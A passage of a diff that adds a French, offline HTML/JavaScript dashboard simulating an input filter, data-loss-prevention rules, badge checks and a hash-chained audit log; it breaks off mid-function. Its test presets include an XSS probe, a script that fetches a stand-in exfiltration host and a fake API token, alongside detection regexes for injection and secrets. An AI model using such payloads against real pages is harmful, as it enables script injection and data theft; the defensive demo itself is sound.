@@ -1,0 +1,1373 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <!-- Politique de sécurité stricte : aucune ressource externe, aucun appel réseau -->
+  <meta http-equiv="Content-Security-Policy" content="default-src 'none'; style-src 'unsafe-inline'; script-src 'unsafe-inline'; connect-src 'none'; img-src 'none'; font-src 'none'; frame-src 'none';" />
+  <title>AI23N-RUNTIME · Z-PUCE-V9-DLP-CLOCH (BIN.HTML)</title>
+  <style>
+    /* =========================================================================
+       FEUILLE DE STYLE AUTONOME — MODE SOMBRE HAUTE LISIBILITÉ (CSS3 NATIF)
+       Aucune police externe : pile système monospace et sans-serif locale.
+       ========================================================================= */
+    :root {
+      --bg-canvas: #0b1120;
+      --bg-surface: #111a2e;
+      --bg-surface-alt: #16223b;
+      --border-subtle: #1e293b;
+      --border-strong: #334155;
+      --text-primary: #f1f5f9;
+      --text-secondary: #94a3b8;
+      --text-muted: #64748b;
+      --accent-sky: #0ea5e9;
+      --accent-emerald: #10b981;
+      --accent-amber: #f59e0b;
+      --accent-crimson: #ef4444;
+      --font-sans: ui-sans-serif, system-ui, -apple-system, BlinkMacSystemFont, "Segoe UI", sans-serif;
+      --font-mono: ui-monospace, SFMono-Regular, Menlo, Monaco, Consolas, "Liberation Mono", monospace;
+    }
+
+    * {
+      box-sizing: border-box;
+    }
+
+    body {
+      margin: 0;
+      background-color: var(--bg-canvas);
+      color: var(--text-primary);
+      font-family: var(--font-sans);
+      font-size: 14px;
+      line-height: 1.5;
+      -webkit-font-smoothing: antialiased;
+    }
+
+    .mono {
+      font-family: var(--font-mono);
+      font-variant-numeric: tabular-nums;
+    }
+
+    /* En-tête principal à 3 zones : Titre — Métadonnées sobres — Actions */
+    .topbar {
+      display: flex;
+      flex-wrap: wrap;
+      align-items: center;
+      justify-content: space-between;
+      gap: 16px;
+      padding: 16px 24px;
+      border-bottom: 1px solid var(--border-subtle);
+      background-color: var(--bg-surface);
+    }
+
+    .brand-title {
+      font-size: 17px;
+      font-weight: 700;
+      letter-spacing: -0.01em;
+      color: var(--text-primary);
+      margin: 0;
+      white-space: nowrap;
+    }
+
+    .meta-strip {
+      display: flex;
+      flex-wrap: wrap;
+      align-items: center;
+      gap: 10px;
+      font-size: 12px;
+      color: var(--text-secondary);
+    }
+
+    .meta-sep {
+      color: var(--text-muted);
+    }
+
+    .controls {
+      display: flex;
+      flex-wrap: wrap;
+      align-items: center;
+      gap: 8px;
+    }
+
+    button {
+      font-family: var(--font-sans);
+      font-size: 12px;
+      font-weight: 600;
+      padding: 9px 16px;
+      border-radius: 6px;
+      border: 1px solid var(--border-strong);
+      background-color: var(--bg-surface-alt);
+      color: var(--text-primary);
+      cursor: pointer;
+      white-space: nowrap;
+      transition: background-color 150ms ease, border-color 150ms ease, transform 120ms ease;
+    }
+
+    button:hover:not(:disabled) {
+      background-color: #1e293b;
+      border-color: #475569;
+    }
+
+    button:active:not(:disabled) {
+      transform: translateY(1px);
+    }
+
+    button:focus-visible,
+    input:focus-visible,
+    select:focus-visible,
+    textarea:focus-visible {
+      outline: 2px solid var(--accent-sky);
+      outline-offset: 2px;
+    }
+
+    button:disabled {
+      opacity: 0.45;
+      cursor: not-allowed;
+    }
+
+    .btn-start {
+      background-color: #065f46;
+      border-color: #10b981;
+      color: #ecfdf5;
+    }
+    .btn-start:hover:not(:disabled) {
+      background-color: #047857;
+    }
+
+    .btn-stop {
+      background-color: #7f1d1d;
+      border-color: #ef4444;
+      color: #fef2f2;
+    }
+    .btn-stop:hover:not(:disabled) {
+      background-color: #991b1b;
+    }
+
+    .btn-export {
+      background-color: #0c4a6e;
+      border-color: #0ea5e9;
+      color: #f0f9ff;
+    }
+    .btn-export:hover:not(:disabled) {
+      background-color: #075985;
+    }
+
+    /* Conteneur principal */
+    .workspace {
+      max-width: 1440px;
+      margin: 0 auto;
+      padding: 20px 24px 40px;
+      display: grid;
+      gap: 20px;
+    }
+
+    /* Bannière d'avertissement expérimental obligatoire */
+    .disclaimer-bar {
+      padding: 12px 16px;
+      border: 1px solid #78350f;
+      background-color: #1c1408;
+      border-radius: 8px;
+      color: #fde68a;
+      font-size: 13px;
+    }
+
+    /* Grille métrique d'état du runtime */
+    .runtime-grid {
+      display: grid;
+      grid-template-columns: repeat(auto-fit, minmax(200px, 1fr));
+      gap: 12px;
+    }
+
+    .panel {
+      background-color: var(--bg-surface);
+      border: 1px solid var(--border-subtle);
+      border-radius: 8px;
+      padding: 16px;
+    }
+
+    .panel-title {
+      margin: 0 0 12px 0;
+      font-size: 14px;
+      font-weight: 600;
+      color: var(--text-primary);
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 12px;
+    }
+
+    .stat-label {
+      font-size: 12px;
+      color: var(--text-secondary);
+      margin-bottom: 4px;
+    }
+
+    .stat-value {
+      font-size: 18px;
+      font-weight: 700;
+      color: var(--text-primary);
+    }
+
+    .stat-sub {
+      font-size: 12px;
+      color: var(--text-muted);
+      margin-top: 4px;
+    }
+
+    /* Chaîne de la boucle d'exécution 5 phases */
+    .loop-track {
+      display: grid;
+      grid-template-columns: repeat(5, minmax(120px, 1fr));
+      gap: 8px;
+    }
+
+    @media (max-width: 840px) {
+      .loop-track {
+        grid-template-columns: 1fr;
+      }
+    }
+
+    .loop-step {
+      padding: 10px 12px;
+      border-radius: 6px;
+      border: 1px solid var(--border-subtle);
+      background-color: var(--bg-canvas);
+      transition: border-color 150ms ease, background-color 150ms ease;
+    }
+
+    .loop-step.active {
+      border-color: var(--accent-sky);
+      background-color: #0c233b;
+    }
+
+    .loop-step-index {
+      font-size: 11px;
+      color: var(--text-muted);
+    }
+
+    .loop-step-name {
+      font-size: 13px;
+      font-weight: 700;
+      color: var(--text-primary);
+      margin-top: 2px;
+    }
+
+    .loop-step-module {
+      font-size: 11px;
+      color: var(--text-secondary);
+      margin-top: 2px;
+    }
+
+    /* Grille des 8 modules */
+    .modules-grid {
+      display: grid;
+      grid-template-columns: repeat(auto-fill, minmax(260px, 1fr));
+      gap: 12px;
+    }
+
+    .module-card {
+      padding: 12px 14px;
+      border-radius: 6px;
+      border: 1px solid var(--border-subtle);
+      background-color: var(--bg-canvas);
+    }
+
+    .module-header {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 8px;
+      margin-bottom: 6px;
+    }
+
+    .module-name {
+      font-size: 13px;
+      font-weight: 700;
+      color: var(--text-primary);
+    }
+
+    .status-text {
+      font-size: 11px;
+      font-weight: 700;
+    }
+    .status-ACTIVE, .status-PASS, .status-RUNNING, .status-SIMULATION_VALIDE, .status-ALLOW { color: var(--accent-emerald); }
+    .status-WARN, .status-REDACTED, .status-EXPIRE { color: var(--accent-amber); }
+    .status-ALERT, .status-HALTED, .status-BLOCK, .status-BLOCKED, .status-ERROR, .status-QUARANTINE, .status-INVALIDE, .status-REVOQUE { color: var(--accent-crimson); }
+    .status-IDLE, .status-STOPPED, .status-INFO { color: var(--text-secondary); }
+
+    .module-role {
+      font-size: 12px;
+      color: var(--text-secondary);
+      margin-bottom: 8px;
+    }
+
+    .module-meta {
+      font-size: 11px;
+      color: var(--text-muted);
+      display: flex;
+      justify-content: space-between;
+      gap: 8px;
+    }
+
+    /* Disposition 2 colonnes pour banc d'entrée & vérification de badge */
+    .split-two {
+      display: grid;
+      grid-template-columns: 1fr 1fr;
+      gap: 20px;
+    }
+
+    @media (max-width: 980px) {
+      .split-two {
+        grid-template-columns: 1fr;
+      }
+    }
+
+    .field-row {
+      display: flex;
+      flex-wrap: wrap;
+      gap: 8px;
+      margin-bottom: 10px;
+    }
+
+    input[type="text"],
+    textarea,
+    select {
+      width: 100%;
+      background-color: var(--bg-canvas);
+      border: 1px solid var(--border-strong);
+      border-radius: 6px;
+      color: var(--text-primary);
+      font-family: var(--font-mono);
+      font-size: 12px;
+      padding: 9px 12px;
+    }
+
+    .preset-row {
+      display: flex;
+      flex-wrap: wrap;
+      gap: 6px;
+      margin-top: 8px;
+    }
+
+    .btn-subtle {
+      padding: 6px 10px;
+      font-size: 11px;
+      font-weight: 500;
+    }
+
+    /* Tables d'événements et DLP */
+    .table-wrap {
+      overflow-x: auto;
+      max-height: 320px;
+      overflow-y: auto;
+      border: 1px solid var(--border-subtle);
+      border-radius: 6px;
+      background-color: var(--bg-canvas);
+    }
+
+    table {
+      width: 100%;
+      border-collapse: collapse;
+      font-size: 12px;
+      text-align: left;
+    }
+
+    th {
+      position: sticky;
+      top: 0;
+      background-color: var(--bg-surface-alt);
+      color: var(--text-secondary);
+      font-weight: 600;
+      padding: 8px 10px;
+      border-bottom: 1px solid var(--border-subtle);
+      white-space: nowrap;
+    }
+
+    td {
+      padding: 7px 10px;
+      border-bottom: 1px solid var(--border-subtle);
+      vertical-align: top;
+    }
+
+    tr:hover td {
+      background-color: rgba(30, 41, 59, 0.45);
+    }
+
+    .badge-result-box {
+      margin-top: 12px;
+      padding: 12px;
+      border: 1px solid var(--border-subtle);
+      border-radius: 6px;
+      background-color: var(--bg-canvas);
+      font-size: 12px;
+    }
+
+    .kv-line {
+      display: flex;
+      justify-content: space-between;
+      gap: 12px;
+      padding: 4px 0;
+      border-bottom: 1px solid var(--border-subtle);
+    }
+    .kv-line:last-child {
+      border-bottom: none;
+    }
+    .kv-key { color: var(--text-secondary); }
+    .kv-val { color: var(--text-primary); text-align: right; word-break: break-all; }
+  </style>
+</head>
+<body>
+  <!-- =========================================================================
+       INTERFACE HTML5 AUTONOME : AI23N-RUNTIME + Z-PUCE-V9-DLP-CLOCH
+       ========================================================================= -->
+  <header class="topbar">
+    <h1 class="brand-title">AI23N-RUNTIME · Z-PUCE-V9-DLP-CLOCH</h1>
+    <div class="meta-strip mono" aria-label="Métadonnées d'exécution">
+      <span>MODE : EXPERIMENTAL / LOCAL / OFFLINE</span>
+      <span class="meta-sep">/</span>
+      <span>RÉSEAU : ISOLÉ (ZÉRO EXFILTRATION)</span>
+      <span class="meta-sep">/</span>
+      <span id="top-integrity-hash">SHA-256 : --</span>
+    </div>
+    <div class="controls">
+      <button type="button" id="btn-start" class="btn-start">START</button>
+      <button type="button" id="btn-step" title="Exécuter un cycle unique de la boucle">CYCLE TEST</button>
+      <button type="button" id="btn-stop" class="btn-stop" disabled>STOP</button>
+      <button type="button" id="btn-export" class="btn-export">EXPORT LOG</button>
+    </div>
+  </header>
+
+  <main class="workspace">
+    <!-- Avertissement obligatoire : aucune prétention de certification officielle -->
+    <section class="disclaimer-bar" role="note" aria-label="Avertissement expérimental">
+      <strong>AVERTISSEMENT EXPÉRIMENTAL :</strong> Environnement de simulation autonome exécuté localement dans le navigateur.
+      Ne jamais présenter une simulation locale comme une certification officielle ni comme une preuve cryptographique sans validation indépendante.
+    </section>
+
+    <!-- 1. État du runtime -->
+    <section class="panel" aria-labelledby="title-runtime">
+      <h2 id="title-runtime" class="panel-title">
+        <span>État du runtime</span>
+        <span id="runtime-lifecycle-label" class="mono status-text status-STOPPED">STOPPED</span>
+      </h2>
+      <div class="runtime-grid">
+        <div class="module-card">
+          <div class="stat-label">Cycle exécuté</div>
+          <div id="stat-cycles" class="stat-value mono">0</div>
+          <div id="stat-started" class="stat-sub mono">Démarrage : --</div>
+        </div>
+        <div class="module-card">
+          <div class="stat-label">Phase active</div>
+          <div id="stat-phase" class="stat-value mono">IDLE</div>
+          <div id="stat-last-tick" class="stat-sub mono">Dernier battement : --</div>
+        </div>
+        <div class="module-card">
+          <div class="stat-label">Intégrité &amp; scellement</div>
+          <div id="stat-integrity" class="stat-value mono status-PASS">CONFORME</div>
+          <div id="stat-digest" class="stat-sub mono">Empreinte : --</div>
+        </div>
+        <div class="module-card">
+          <div class="stat-label">Incidents DLP / Refus</div>
+          <div id="stat-dlp-count" class="stat-value mono">0</div>
+          <div id="stat-audit-count" class="stat-sub mono">Audit horodaté : 0 entrée(s)</div>
+        </div>
+      </div>
+
+      <!-- Visualisation de la boucle d'exécution -->
+      <div style="margin-top: 14px;">
+        <div class="stat-label" style="margin-bottom: 8px;">Boucle d'exécution traçable</div>
+        <div class="loop-track" id="loop-track">
+          <div class="loop-step" data-phase="PERCEPTION">
+            <div class="loop-step-index mono">01</div>
+            <div class="loop-step-name">PERCEPTION</div>
+            <div class="loop-step-module mono">INPUT_GATE</div>
+          </div>
+          <div class="loop-step" data-phase="MEMORY">
+            <div class="loop-step-index mono">02</div>
+            <div class="loop-step-name">MEMORY</div>
+            <div class="loop-step-module mono">MEMORY_TRACE</div>
+          </div>
+          <div class="loop-step" data-phase="REASONING">
+            <div class="loop-step-index mono">03</div>
+            <div class="loop-step-name">REASONING</div>
+            <div class="loop-step-module mono">REASONING_LOOP</div>
+          </div>
+          <div class="loop-step" data-phase="ACTION">
+            <div class="loop-step-index mono">04</div>
+            <div class="loop-step-name">ACTION</div>
+            <div class="loop-step-module mono">DLP_GUARD</div>
+          </div>
+          <div class="loop-step" data-phase="FEEDBACK">
+            <div class="loop-step-index mono">05</div>
+            <div class="loop-step-name">FEEDBACK</div>
+            <div class="loop-step-module mono">CORE_ENGINE · AUDIT_LOG</div>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- 2. État des modules -->
+    <section class="panel" aria-labelledby="title-modules">
+      <h2 id="title-modules" class="panel-title">
+        <span>État des modules</span>
+        <span class="mono" style="font-size: 12px; color: var(--text-secondary);">8 / 8 enregistrés</span>
+      </h2>
+      <div id="modules-grid" class="modules-grid"></div>
+    </section>
+
+    <!-- 3. Banc d'entrée INPUT_GATE + Vérification de badge -->
+    <div class="split-two">
+      <section class="panel" aria-labelledby="title-input-gate">
+        <h2 id="title-input-gate" class="panel-title">
+          <span>Contrôle des entrées (INPUT_GATE)</span>
+          <button type="button" id="btn-tamper-test" class="btn-subtle">Tester intégrité</button>
+        </h2>
+        <form id="input-form">
+          <div class="field-row">
+            <textarea id="input-payload" rows="3" maxlength="600" placeholder="Saisir un signal local à injecter dans la boucle PERCEPTION → FEEDBACK..."></textarea>
+          </div>
+          <div class="controls">
+            <button type="submit" class="btn-export">Soumettre à INPUT_GATE</button>
+            <button type="button" id="btn-restore-seal" class="btn-subtle">Vérifier / Restaurer scellement</button>
+          </div>
+        </form>
+        <div class="preset-row" aria-label="Exemples de test de sécurité">
+          <button type="button" class="btn-subtle" data-sample="CAPTEUR_LOCAL_02: temp=20.8C statut=NOMINAL">Signal nominal</button>
+          <button type="button" class="btn-subtle" data-sample="CONTACT_PII: alice@exemple.local IBAN=FR7630006000011234567890189">Test PII (DLP)</button>
+          <button type="button" class="btn-subtle" data-sample="<script>alert('xss')</script>">Test injection &lt;script&gt;</button>
+          <button type="button" class="btn-subtle" data-sample="EXPORT_SYNC: https://exfil.invalid/data token=sk-test1234567890abcdef">Test exfiltration URL</button>
+        </div>
+      </section>
+
+      <section class="panel" aria-labelledby="title-badge">
+        <h2 id="title-badge" class="panel-title">
+          <span>Vérification de badge (BADGE_VERIFY)</span>
+          <span class="mono" style="font-size: 11px; color: var(--accent-amber);">SIMULATION LOCALE</span>
+        </h2>
+        <form id="badge-form">
+          <div class="field-row" style="flex-wrap: nowrap;">
+            <input type="text" id="badge-input" value="Z9-CERT-2026-ALPHA-01" placeholder="Identifiant badge (ex: Z9-CERT-2026-ALPHA-01)" />
+            <button type="submit" class="btn-export">Vérifier</button>
+          </div>
+        </form>
+        <div class="preset-row">
+          <button type="button" class="btn-subtle" data-badge="Z9-CERT-2026-ALPHA-01">Valide (simulé)</button>
+          <button type="button" class="btn-subtle" data-badge="Z9-CERT-2024-EXP-03">Expiré</button>
+          <button type="button" class="btn-subtle" data-badge="Z9-CERT-2025-REV-04">Révoqué</button>
+          <button type="button" class="btn-subtle" data-badge="BADGE-INCONNU-99">Invalide</button>
+        </div>
+        <div id="badge-result" class="badge-result-box mono">
+          Aucune vérification effectuée.
+        </div>
+      </section>
+    </div>
+
+    <!-- 4. Console d'événements (AUDIT_LOG) -->
+    <section class="panel" aria-labelledby="title-console">
+      <h2 id="title-console" class="panel-title">
+        <span>Console d'événements (AUDIT_LOG)</span>
+        <select id="severity-filter" style="width: auto; padding: 5px 10px;" aria-label="Filtrer par sévérité">
+          <option value="ALL">Toutes sévérités</option>
+          <option value="PASS">PASS</option>
+          <option value="INFO">INFO</option>
+          <option value="WARN">WARN</option>
+          <option value="BLOCK">BLOCK</option>
+          <option value="ERROR">ERROR</option>
+        </select>
+      </h2>
+      <div class="table-wrap">
+        <table>
+          <thead>
+            <tr>
+              <th>#</th>
+              <th>Horodatage ISO</th>
+              <th>Cycle</th>
+              <th>Phase</th>
+              <th>Module</th>
+              <th>Niveau</th>
+              <th>Événement</th>
+              <th>Hachage chaîné</th>
+            </tr>
+          </thead>
+          <tbody id="audit-tbody" class="mono"></tbody>
+        </table>
+      </div>
+    </section>
+
+    <!-- 5. Journal DLP (DLP_GUARD) -->
+    <section class="panel" aria-labelledby="title-dlp">
+      <h2 id="title-dlp" class="panel-title">
+        <span>Journal DLP (DLP_GUARD · Z-PUCE-V9-DLP-CLOCH)</span>
+        <span id="dlp-summary" class="mono" style="font-size: 12px; color: var(--text-secondary);">0 inspection</span>
+      </h2>
+      <div class="table-wrap">
+        <table>
+          <thead>
+            <tr>
+              <th>#</th>
+              <th>Horodatage ISO</th>
+              <th>Cycle</th>
+              <th>Règle</th>
+              <th>Verdict</th>
+              <th>Sévérité</th>
+              <th>Aperçu assaini</th>
+            </tr>
+          </thead>
+          <tbody id="dlp-tbody" class="mono"></tbody>
+        </table>
+      </div>
+    </section>
+  </main>
+
+  <script>
+    /* =========================================================================
+       AI23N-RUNTIME + Z-PUCE-V9-DLP-CLOCH — MOTEUR JAVASCRIPT NATIF AUTONOME
+       Mode : EXPERIMENTAL / LOCAL / OFFLINE
+       Garanties :
+         - Aucune dépendance externe, aucun fetch/XHR/WebSocket/sendBeacon
+         - Aucun eval(), new Function(), ni innerHTML sur des données dynamiques
+         - Politiques gelées par Object.freeze() et vérifiées par SHA-256 local
+       ========================================================================= */
+    (function () {
+      'use strict';
+
+      const SIMULATION_DISCLAIMER =
+        'SIMULATION EXPÉRIMENTALE LOCALE — Ne jamais présenter comme une certification officielle ni une preuve cryptographique sans validation indépendante.';
+
+      // Politique immuable protégée contre les modifications non autorisées
+      const SEALED_POLICY = Object.freeze({
+        runtime: 'AI23N-RUNTIME',
+        module: 'Z-PUCE-V9-DLP-CLOCH',
+        maxInputLength: 512,
+        maxAuditEntries: 250,
+        maxMemoryFrames: 64,
+        allowArbitraryCode: false,
+        allowExternalNetwork: false
+      });
+
+      // Règles anti-injection de scripts (INPUT_GATE)
+      const INJECTION_RULES = Object.freeze([
+        Object.freeze({ id: 'INJ-SCRIPT-TAG', label: 'Balise <script> refusée', pattern: /<\s*\/?\s*script\b/i }),
+        Object.freeze({ id: 'INJ-EVENT-HANDLER', label: 'Attribut événementiel DOM (on*=)', pattern: /\bon[a-z]{2,20}\s*=/i }),
+        Object.freeze({ id: 'INJ-JS-URI', label: 'URI javascript:/vbscript: interdite', pattern: /(?:javascript|vbscript)\s*:/i }),
+        Object.freeze({ id: 'INJ-CODE-EXEC', label: 'Exécution dynamique (eval/Function)', pattern: /\b(?:eval|Function|setTimeout|setInterval)\s*\(/i }),
+        Object.freeze({ id: 'INJ-DOM-TAG', label: 'Balise HTML active interdite', pattern: /<\s*(?:iframe|object|embed|svg|link|style)\b/i }),
+        Object.freeze({ id: 'INJ-DATA-HTML', label: 'Payload data:text/html interdit', pattern: /data\s*:\s*text\/html/i })
+      ]);
+
+      // Règles de contrôle des flux de données (DLP_GUARD)
+      const DLP_RULES = Object.freeze([
+        Object.freeze({ id: 'DLP-EXFIL-URL', label: 'Référence réseau externe bloquée', severity: 'CRITICAL', action: 'BLOCKED', pattern: /\b(?:https?|wss?|ftp):\/\/[^\s]+/i }),
+        Object.freeze({ id: 'DLP-PRIVATE-KEY', label: 'Clé privée PEM détectée', severity: 'CRITICAL', action: 'BLOCKED', pattern: /-----BEGIN\s+(?:RSA\s+|EC\s+|OPENSSH\s+)?PRIVATE\s+KEY-----/i }),
+        Object.freeze({ id: 'DLP-API-TOKEN', label: 'Jeton ou clé API potentielle', severity: 'HIGH', action: 'REDACTED', pattern: /\b(?:AIza[0-9A-Za-z_-]{20,}|sk-[A-Za-z0-9]{16,}|ghp_[A-Za-z0-9]{20,}|eyJ[A-Za-z0-9_-]{10,}\.[A-Za-z0-9_-]{10,})\b/ }),
+        Object.freeze({ id: 'DLP-IBAN', label: 'Identifiant IBAN détecté', severity: 'HIGH', action: 'REDACTED', pattern: /\b[A-Z]{2}\d{2}[A-Z0-9]{11,26}\b/ }),
+        Object.freeze({ id: 'DLP-EMAIL-PII', label: 'Adresse courriel détectée (PII)', severity: 'MEDIUM', action: 'REDACTED', pattern: /\b[A-Za-z0-9._%+-]+@[A-Za-z0-9.-]+\.[A-Za-z]{2,}\b/ })
+      ]);
+
+      // Registre local de badges simulés (aucune autorité de certification)
+      const LOCAL_TEST_BADGES = Object.freeze({
+        'Z9-CERT-2026-ALPHA-01': Object.freeze({ namespace: 'ia22.core.cockpit.gemini', role: 'OPERATEUR_LOCAL_SANDBOX', expiresAt: '2027-12-31T23:59:59Z', revoked: false, seed: 'LOCAL_SEED_ALPHA' }),
+        'Z9-CERT-2026-AUDIT-02': Object.freeze({ namespace: 'ia22.audit.offline', role: 'LECTURE_JOURNAL_DLP', expiresAt: '2027-06-30T23:59:59Z', revoked: false, seed: 'LOCAL_SEED_AUDIT' }),
+        'Z9-CERT-2024-EXP-03': Object.freeze({ namespace: 'ia22.core.legacy', role: 'OPERATEUR_TEMPORAIRE', expiresAt: '2024-05-01T00:00:00Z', revoked: false, seed: 'LOCAL_SEED_EXP' }),
+        'Z9-CERT-2025-REV-04': Object.freeze({ namespace: 'ia22.core.cockpit.gemini', role: 'ACCES_REVOQUE', expiresAt: '2027-01-01T00:00:00Z', revoked: true, seed: 'LOCAL_SEED_REV' })
+      });
+
+      const SAMPLE_SIGNALS = Object.freeze([
+        'CAPTEUR_CLOCH_01: temperature=21.4C pression=1013hPa etat=NOMINAL',
+        'POLICY_PROBE: verifier_isolation_reseau_locale mode=offline',
+        'NOTIFICATION_OPERATEUR: contact=operateur.test@exemple.local compte=FR7630006000011234567890189',
+        '<script>fetch("https://exfil.invalid/leak")</script>',
+        'SYNC_EXPORT: target=https://external-relay.invalid/ingest token=sk-test1234567890abcdef'
+      ]);
+
+      /**
+       * SHA-256 natif pur JavaScript (FIPS 180-4) pour fonctionner en mode file://
+       * sans dépendre de window.crypto.subtle ni d'aucune bibliothèque externe.
+       */
+      function sha256Hex(input) {
+        const bytes = new TextEncoder().encode(String(input));
+        const k = new Uint32Array([
+          0x428a2f98, 0x71374491, 0xb5c0fbcf, 0xe9b5dba5, 0x3956c25b, 0x59f111f1, 0x923f82a4, 0xab1c5ed5,
+          0xd807aa98, 0x12835b01, 0x243185be, 0x550c7dc3, 0x72be5d74, 0x80deb1fe, 0x9bdc06a7, 0xc19bf174,
+          0xe49b69c1, 0xefbe4786, 0x0fc19dc6, 0x240ca1cc, 0x2de92c6f, 0x4a7484aa, 0x5cb0a9dc, 0x76f988da,
+          0x983e5152, 0xa831c66d, 0xb00327c8, 0xbf597fc7, 0xc6e00bf3, 0xd5a79147, 0x06ca6351, 0x14292967,
+          0x27b70a85, 0x2e1b2138, 0x4d2c6dfc, 0x53380d13, 0x650a7354, 0x766a0abb, 0x81c2c92e, 0x92722c85,
+          0xa2bfe8a1, 0xa81a664b, 0xc24b8b70, 0xc76c51a3, 0xd192e819, 0xd6990624, 0xf40e3585, 0x106aa070,
+          0x19a4c116, 0x1e376c08, 0x2748774c, 0x34b0bcb5, 0x391c0cb3, 0x4ed8aa4a, 0x5b9cca4f, 0x682e6ff3,
+          0x748f82ee, 0x78a5636f, 0x84c87814, 0x8cc70208, 0x90befffa, 0xa4506ceb, 0xbef9a3f7, 0xc67178f2
+        ]);
+        const bitLen = bytes.length * 8;
+        const paddedLen = Math.ceil((bytes.length + 9) / 64) * 64;
+        const padded = new Uint8Array(paddedLen);
+        padded.set(bytes);
+        padded[bytes.length] = 0x80;
+        const view = new DataView(padded.buffer);
+        view.setUint32(paddedLen - 8, Math.floor(bitLen / 0x100000000), false);
+        view.setUint32(paddedLen - 4, bitLen >>> 0, false);
+
+        let h0 = 0x6a09e667, h1 = 0xbb67ae85, h2 = 0x3c6ef372, h3 = 0xa54ff53a;
+        let h4 = 0x510e527f, h5 = 0x9b05688c, h6 = 0x1f83d9ab, h7 = 0x5be0cd19;
+        const w = new Uint32Array(64);
+        const rotr = function (x, n) { return (x >>> n) | (x << (32 - n)); };
+
+        for (let offset = 0; offset < paddedLen; offset += 64) {
+          for (let i = 0; i < 16; i++) w[i] = view.getUint32(offset + i * 4, false);
+          for (let i = 16; i < 64; i++) {
+            const s0 = rotr(w[i - 15], 7) ^ rotr(w[i - 15], 18) ^ (w[i - 15] >>> 3);
+            const s1 = rotr(w[i - 2], 17) ^ rotr(w[i - 2], 19) ^ (w[i - 2] >>> 10);
+            w[i] = (w[i - 16] + s0 + w[i - 7] + s1) >>> 0;
+          }
+          let a = h0, b = h1, c = h2, d = h3, e = h4, f = h5, g = h6, h = h7;
+          for (let i = 0; i < 64; i++) {
+            const S1 = rotr(e, 6) ^ rotr(e, 11) ^ rotr(e, 25);
+            const ch = (e & f) ^ (~e & g);
+            const temp1 = (h + S1 + ch + k[i] + w[i]) >>> 0;
+            const S0 = rotr(a, 2) ^ rotr(a, 13) ^ rotr(a, 22);
+            const maj = (a & b) ^ (a & c) ^ (b & c);
+            const temp2 = (S0 + maj) >>> 0;
+            h = g; g = f; f = e; e = (d + temp1) >>> 0;
+            d = c; c = b; b = a; a = (temp1 + temp2) >>> 0;
+          }
+          h0 = (h0 + a) >>> 0; h1 = (h1 + b) >>> 0; h2 = (h2 + c) >>> 0; h3 = (h3 + d) >>> 0;
+          h4 = (h4 + e) >>> 0; h5 = (h5 + f) >>> 0; h6 = (h6 + g) >>> 0; h7 = (h7 + h) >>> 0;
+        }
+        return [h0, h1, h2, h3, h4, h5, h6, h7].map(function (v) {
+          return v.toString(16).padStart(8, '0');
+        }).join('');
+      }
+
+      // État central du runtime (non exposé à window pour éviter toute altération directe)
+      const runtimeState = {
+        lifecycle: 'STOPPED',
+        currentPhase: 'IDLE',
+        cycleCount: 0,
+        startedAt: null,
+        lastTickAt: null,
+        tamperSimulated: false,
+        baselineDigest: '',
+        currentDigest: '',
+        auditSeq: 0,
+        sampleCursor: 0,
+        loopTimer: null,
+        auditLog: [],
+        dlpJournal: [],
+        memoryTrace: [],
+        lastBadge: null,
+        modules: {
+          CORE_ENGINE: { role: 'Orchestrateur principal & boucle 5 phases', health: 'IDLE', ops: 0, note: 'En attente de démarrage' },
+          INPUT_GATE: { role: 'Contrôle des entrées & refus injections', health: 'IDLE', ops: 0, note: 'Pare-feu armé' },
+          MEMORY_TRACE: { role: 'Journal mémoire borné des cycles locaux', health: 'IDLE', ops: 0, note: '0 trame' },
+          REASONING_LOOP: { role: 'Traitement logique déterministe sans eval', health: 'IDLE', ops: 0, note: 'Règles locales prêtes' },
+          DLP_GUARD: { role: 'Contrôle des flux & masquage Z-PUCE-V9', health: 'IDLE', ops: 0, note: 'Zéro exfiltration' },
+          INTEGRITY_CHECK: { role: 'Vérification SHA-256 & scellement', health: 'IDLE', ops: 0, note: 'Empreinte conforme' },
+          BADGE_VERIFY: { role: 'Vérification des identifiants simulés', health: 'IDLE', ops: 0, note: 'Aucune vérification' },
+          AUDIT_LOG: { role: 'Traçabilité horodatée chaînée', health: 'IDLE', ops: 0, note: 'Chaîne initialisée' }
+        }
+      };
+
+      function computeManifestDigest(tampered) {
+        return sha256Hex(JSON.stringify({
+          policy: SEALED_POLICY,
+          modules: Object.keys(runtimeState.modules),
+          tampered: Boolean(tampered)
+        }));
+      }
+
+      function touchModule(id, health, note) {
+        const mod = runtimeState.modules[id];
+        if (!mod) return;
+        mod.health = health;
+        mod.ops += 1;
+        mod.note = note;
+      }
+
+      /* -----------------------------------------------------------------------
+         AUDIT_LOG : enregistrement horodaté chaîné par hachage SHA-256
+         ----------------------------------------------------------------------- */
+      function recordAudit(moduleId, phase, severity, message) {
+        runtimeState.auditSeq += 1;
+        const ts = new Date().toISOString();
+        const prevHash = runtimeState.auditLog.length > 0 ? runtimeState.auditLog[0].entryHash : '0'.repeat(64);
+        const entryHash = sha256Hex(
+          runtimeState.auditSeq + '|' + ts + '|' + runtimeState.cycleCount + '|' + phase + '|' + moduleId + '|' + severity + '|' + message + '|' + prevHash
+        );
+        runtimeState.auditLog.unshift({
+          seq: runtimeState.auditSeq,
+          timestamp: ts,
+          cycle: runtimeState.cycleCount,
+          phase: phase,
+          module: moduleId,
+          severity: severity,
+          message: message,
+          prevHash: prevHash,
+          entryHash: entryHash
+        });
+        if (runtimeState.auditLog.length > SEALED_POLICY.maxAuditEntries) {
+          runtimeState.auditLog.length = SEALED_POLICY.maxAuditEntries;
+        }
+        runtimeState.modules.AUDIT_LOG.ops += 1;
+        runtimeState.modules.AUDIT_LOG.note = '#' + runtimeState.auditSeq + ' · ' + entryHash.slice(0, 10) + '…';
+        if (runtimeState.lifecycle === 'RUNNING') {
+          runtimeState.modules.AUDIT_LOG.health = 'ACTIVE';
+        }
+      }
+
+      /* -----------------------------------------------------------------------
+         INTEGRITY_CHECK : contrôle d'intégrité et protection contre altération
+         ----------------------------------------------------------------------- */
+      function verifyIntegrity() {
+        const digest = computeManifestDigest(runtimeState.tamperSimulated);
+        const policyFrozen = Object.isFrozen(SEALED_POLICY);
+        runtimeState.currentDigest = digest;
